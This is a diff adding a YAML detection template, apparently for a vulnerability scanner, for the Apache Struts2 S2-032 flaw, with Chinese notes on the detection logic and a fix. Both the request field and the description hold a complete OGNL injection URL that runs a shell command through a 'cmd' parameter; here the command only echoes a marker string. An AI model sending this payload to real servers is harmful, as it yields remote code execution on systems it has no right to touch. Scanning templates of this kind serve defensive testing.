@@ -1,0 +1,58 @@
+Id:
+VulnIde: 'vuln-Tss-0453-3'
+Name: 'S2_032'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/?method:%23_memberAccess%3D@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,%23res%3D%40org.apache.struts2.ServletActionContext%40getResponse(),%23res.setCharacterEncoding(%23parameters.encoding%5B0%5D),%23w%3D%23res.getWriter(),%23s%3Dnew+java.util.Scanner(@java.lang.Runtime@getRuntime().exec(%23parameters.cmd%5B0%5D).getInputStream()).useDelimiter(%23parameters.pp%5B0%5D),%23str%3D%23s.hasNext()%3F%23s.next()%3A%23parameters.ppp%5B0%5D,%23w.print(%23str),%23w.close(),1?%23xx:%23request.toString&pp=%5C%5CA&ppp=%20&encoding=UTF-8&cmd=echo%2078468794903108696'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: '78468794903108696'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】# S2_032
+
+  更新时间：2023-12-04
+
+  漏洞编号：
+
+  漏洞说明：
+
+  漏洞特征：
+
+  验证脚本：HTTP
+
+
+  GET /?method:%23_memberAccess%3D@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,%23res%3D%40org.apache.struts2.ServletActionContext%40getResponse(),%23res.setCharacterEncoding(%23parameters.encoding%5B0%5D),%23w%3D%23res.getWriter(),%23s%3Dnew+java.util.Scanner(@java.lang.Runtime@getRuntime().exec(%23parameters.cmd%5B0%5D).getInputStream()).useDelimiter(%23parameters.pp%5B0%5D),%23str%3D%23s.hasNext()%3F%23s.next()%3A%23parameters.ppp%5B0%5D,%23w.print(%23str),%23w.close(),1?%23xx:%23request.toString&pp=%5C%5CA&ppp=%20&encoding=UTF-8&cmd=echo%2078468794903108696 HTTP/1.1
+
+  响应代码特征：-1
+
+  响应内容特征：78468794903108696
+
+  上传文件定位：
+
+  验证文件来源：公众号：渗透安全HackTwo
+  【判定依据】载荷里执行了 `echo 78468794903108696`，响应体出现这个标记串即判定——标记是作者自选的随机串，正常页面不会出现，出现即说明命令真的被执行并回显。
+  【已知边界】标记若太短（如 `echo 1`）会误命中，故只采用 ≥8 字符的标记；无回显的目标应改用反连（oob）类模版。
+  【语料来源】xsssql（xsssql/aid-5851）
+Solution: |-
+  禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
